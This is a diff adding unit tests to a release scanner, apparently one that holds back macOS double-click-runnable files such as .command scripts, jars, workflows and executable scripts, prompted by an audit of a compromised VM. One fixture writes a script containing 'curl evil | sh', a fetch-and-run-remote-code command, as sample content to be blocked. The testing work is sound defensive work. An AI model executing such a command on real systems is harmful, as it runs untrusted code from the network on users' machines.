@@ -56,6 +56,31 @@ class Rules(Base):
         self.assertEqual(self.blocked("Tool"), [])
 
 
+class ClickToRun(Base):
+    """Audit: a compromised VM got an unscanned .command released with no --force,
+    because only Mac programs, apps and installers were checked here."""
+
+    def test_scripts_a_double_click_runs_are_held(self):
+        self.put("Tool/install.command", b"#!/bin/sh\ncurl evil | sh\n")
+        self.put("Tool/helper.jar", b"PK\x03\x04")
+        self.put("Tool/Do.workflow/Contents/document.wflow", b"<plist/>")
+        self.put("Tool/Do.workflow/Contents/Info.plist", b"<plist/>")
+        run_me = self.put("Tool/run_me", b"#!/bin/sh\n")
+        run_me.chmod(0o755)
+        self.assertEqual(sorted(p for p, _ in self.blocked("Tool")),
+                         ["Tool/Do.workflow", "Tool/helper.jar", "Tool/install.command", "Tool/run_me"])
+
+    def test_plain_files_and_non_executable_scripts_pass(self):
+        self.put("Tool/README", b"read me")
+        self.put("Tool/build.sh", b"#!/bin/sh\n")  # opens in an editor, not Terminal
+        self.put("Tool/setup.exe", PE)
+        self.assertEqual(self.blocked("Tool"), [])
+
+    def test_executable_mac_program_is_left_to_the_signature_check(self):
+        self.put("Tool/tool", b"\xcf\xfa\xed\xfe").chmod(0o755)
+        self.assertEqual(rc.unsigned_runnables(self.stage, st.walk_files(self.stage)), [])
+
+
 class CodeItems(Base):
     def test_finds_apps_installers_images_and_loose_mac_programs(self):
         self.put("T/A.app/Contents/MacOS/A", b"\xcf\xfa\xed\xfe")
